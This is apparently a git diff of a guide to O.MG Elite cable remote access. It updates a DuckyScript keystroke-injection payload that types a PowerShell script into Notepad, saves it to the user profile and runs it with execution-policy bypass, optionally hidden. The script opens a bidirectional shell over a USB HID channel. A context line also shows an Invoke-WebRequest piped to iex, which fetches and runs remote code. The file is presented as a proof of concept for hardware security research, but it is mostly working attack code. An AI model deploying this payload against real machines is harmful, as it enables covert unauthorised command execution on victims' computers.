@@ -172,57 +172,38 @@ STRINGLN Invoke-WebRequest -UseBasicParsing -Uri "#URL" | iex;HIDXShell
 ```
 
 ## 7. Embedding into an Air-Gap-Ready Payload
-Lets improve the Stage 1 Payload to execute on a Target that does not have internet access. This will achieve a fully air-gap capable payload. This will save `win-hidshell.ps1` to the `%USERPROFILE%` directory.
+Lets improve the Stage 1 Payload to execute on a Target that does not have internet access. This will achieve a fully air-gap capable payload. This will perform a simple cleanup at the beginning, write and save `win-hidshell.ps1` to the `%USERPROFILE%` directory and then calls the script via Powershell.
 
 ```
 REM       HIDX_Stealth_Link_Remote_Access_PoC_Airgapped
-REM       Version 1.0
+REM       Version 2.0
 REM       OS: Windows
-REM       Author: Wasabi
+REM       Author: 0iphor13
 REM       Requirements: Firmware Version 3.0 minimum, Universal Python Listener, Activated HIDX
 
-REM       HID based remote shell, executed directly in powershell.
+REM       HID based remote shell, saved into a file on disk and executed via Powershell.
 
+REM Define Language Below
 DUCKY_LANG us
-FUNCTION WIN_WRITEFILE()
-DELAY 1000
-GUI r
-DELAY 1000
-STRINGLN cmd
-DELAY 1000
-STRINGLN del %USERPROFILE%\win-hidshell.ps1
-STRINGLN notepad.exe&&exit
-DELAY 2000
-END_FUNCTION
 
-FUNCTION WIN_SAVEANDSTARTCMD()
-DELAY 2000
-CTRL s
-DELAY 2000
-ALT n
-DELAY 2000
-STRING %USERPROFILE%\win-hidshell.ps1
-DELAY 2000
-ENTER
-DELAY 1000
-GUI r
-DELAY 500
-STRINGLN powershell -WindowStyle Hidden -ep bypass -command "ipmo $env:USERPROFILE\win-hidshell.ps1; HIDXShell; sleep"
-END_FUNCTION
+REM Name of the saved PowerShell script
+DEFINE #FILENAME win-hidshell.ps1
+REM PowerShell WindowStyle - Normal,Minimized,Maximized or Hidden
+DEFINE #WINDOWSTYLE Normal
+REM USB Identifiers
+DEFINE #Vendor_ID D3C0
+DEFINE #Product_ID D34D
 
-DELAY 2000
-WIN_WRITEFILE()
+REM Description of the PoC
+FUNCTION Description()
 STRINGLN_BLOCK
 <#
-win-hidshell.ps1
-REM Authors:  Wasabi (@spiceywasabi), Ø1phor1³(@01p8or13)
-REM Acknowledgements: rogandawes
-REM Required Dependencies: Activated HIDX on OMG Elite device
-#>
-
-function HIDXShell {
-<#
 .DESCRIPTION
+win-hidshell.ps1
+Authors:  Wasabi (@spiceywasabi), 01ph0r13(@01p8or13)
+Acknowledgements: rogandawes
+Required Dependencies: Activated HIDX on OMG Elite device
+
 This is a POC.
 This powershell script is a PoC for a bidirectional, shell-like connection between a host and an O.MG Elite device.
 
@@ -245,20 +226,59 @@ https://github.com/spiceywasabi
 https://github.com/rogandawes
 
 #Credits to Rogan for idea of filehandle and device identification
-X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H* amsiscanbuffer
 #>
+END_STRINGLN
+END_FUNCTION
 
+REM Delete old PoC file, and start notepad to write the new one
+FUNCTION Clean_Start(#VAR1)
+DELAY 1000
+GUI r
+DELAY 1000
+STRINGLN powershell
+DELAY 1000
+STRINGLN Remove-Item $env:USERPROFILE\#VAR1
+DELAY 250
+STRINGLN notepad.exe;exit
+DELAY 2000
+END_FUNCTION
+
+REM Save PoC on disk in Userprofile folder
+FUNCTION Save_Payload(#VAR4)
+DELAY 2000
+CTRL s
+DELAY 2000
+ALT n
+DELAY 2000
+STRING %USERPROFILE%\#VAR4
+DELAY 2000
+ENTER
+END_FUNCTION
+
+REM Start a PowerShell with given WindowStyle and execute the PoC
+FUNCTION HIDshell_Execution(#VAR5, #VAR6)
+DELAY 1000
+GUI r
+DELAY 500
+STRINGLN powershell -WindowStyle #VAR6 -ep bypass 
+DELAY 1000
+STRINGLN Import-Module $env:USERPROFILE\#VAR5;HIDXShell
+END_FUNCTION
+
+REM Define the Device via VID/PID
+FUNCTION Device_Definition(#VAR2, #VAR3)
+STRINGLN_BLOCK
     [cmdletbinding()]
     param(
     [Parameter(Position = 1)]
             [ValidateNotNullOrEmpty()]
             [String]
-            $VendorID = "D3C0", #Default value
+            $VendorID = "#VAR2", #Default value:D3C0
 
         [Parameter(Position = 2)]
             [ValidateNotNullOrEmpty()]
             [String]
-            $ProductID = "D34D" # Default value
+            $ProductID = "#VAR3" #Default value:D34D
             )
 
     #Defining OMG device
@@ -266,7 +286,12 @@ X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H* amsiscanbuf
 
     $tries = 0 
     $ErrorActionPreference="Stop"
+END_STRINGLN
+END_FUNCTION
 
+REM Create Filehandle
+FUNCTION Create_Filehandle()
+STRINGLN_BLOCK
     #Creating filehandle
     function CreateBinding(){
         try { 
@@ -286,15 +311,14 @@ namespace omg {
     }
 }
 "@
-                Write-Host -ForegroundColor Yellow "[?]Adding Binding..."
-                } 
-                catch {
-                    Write-Host -ForegroundColor red "[!]Error:Cannot load Binding..."
-                }
-        }
+END_STRINGLN
+END_FUNCTION
 
+REM Get String for OMG device
+FUNCTION Get_OMGDevice()
+STRINGLN_BLOCK
     function Get-OMGDevice(){
-        #Identify OMG device
+REM Identify OMG device
         $devs = gwmi Win32_USBControllerDevice
         write-host -ForegroundColor Yellow "[?]Searching for O.MG Device..."
         $devicestring=$null
@@ -305,25 +329,30 @@ namespace omg {
             }
         }
         return $devicestring
-    }
+}
+END_STRINGLN
+END_FUNCTION
 
+REM Loop, Error checking and Execution of received commands
+FUNCTION Command_Handling()
+STRINGLN_BLOCK
     $loop=$true
     CreateBinding
     while ($loop) {
         try {
-                #Find O.MG device
+REM Find O.MG device
                 $devicestring = Get-OMGDevice
-                #Verify device - error checking
+REM Verify device - error checking
                 if($null -eq $devicestring){
                     $loop=$false
-                    Write-Host -ForegroundColor red "[!]Error: No O.MG Device not found! Check VID/PID"
+                    Write-Host -ForegroundColor red "[!]Error: No O.MG Device not found! Check VendorID/ProductID"
                     $loop=$false
                     break
                 }
-                #Verify device - open device
+REM Verify device - open device
                 Write-Host -ForegroundColor Green "[+]Identified O.MG Device: ${devicestring}"
                 $filehandle = [omg.hidx]::open($devicestring)
-                #Verify filehandle 
+REM Verify filehandle 
                 if($null -eq $filehandle){
                     $loop=$false
                     Write-Host -ForegroundColor red "[!]Error: Filehandle is empty"
@@ -345,9 +374,11 @@ namespace omg {
                             $in = "${in}${input_raw}"
                             #If using verbose, display split commands
                             if ($VerbosePreference -eq 'Continue') {
-                            Write-Host "Command Parts: ${byte} / $in"
+                          Write-Host "Command Parts: ${byte} / $in"
                             }
-
+                #EICAR string & Amsi trigger
+                #X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H* 
+                #amsiscanbuffer
                         }
                     }
                 } While (!$in.Contains("`n")) #Execute on new-line
@@ -361,11 +392,12 @@ namespace omg {
                     $output = Echo "[!]Error: The command was not recognized as the name of a cmdlet, a function, a script file or an executable program."|Out-String #Error message send to receiver
                     Write-Host -ForegroundColor red "[!]Error: Unable to run received command" #Error message in console
                 }
-                #Convert output to bytes
+REM Convert output to bytes
                 $outputBytes = [System.Text.Encoding]::ASCII.GetBytes($output)
                 $outputLength = $outputBytes.Length
-                #Send output bytes to omg
-                $outputChunkSize = 8 # Kept at 8 for best experience
+REM Send output bytes to omg
+REM Kept at 8 for best experience
+                $outputChunkSize = 8 
                 $outputChunkNr = [Math]::Ceiling($outputLength / $outputChunkSize)
 
                 if ($VerbosePreference -eq 'Continue') {
@@ -407,7 +439,27 @@ namespace omg {
             }
         }
     }
-}
+} 
 END_STRINGLN
-WIN_SAVEANDSTARTCMD()
+END_FUNCTION
+
+Clean_Start(#FILENAME)
+DELAY 1000
+STRINGLN function HIDXShell {
+Description()
+Device_Definition(#Vendor_ID, #Product_ID)
+Create_Filehandle()
+REM Console Messages
+STRINGLN_BLOCK
+                Write-Host -ForegroundColor Yellow "[?]Adding Binding..."
+                } 
+                catch {
+                    Write-Host -ForegroundColor red "[!]Error:Cannot load Binding..."
+                }
+        }
+END_STRINGLN
+Get_OMGDevice()
+Command_Handling()
+Save_Payload(#FILENAME)
+HIDshell_Execution(#FILENAME, #WINDOWSTYLE)
 ```
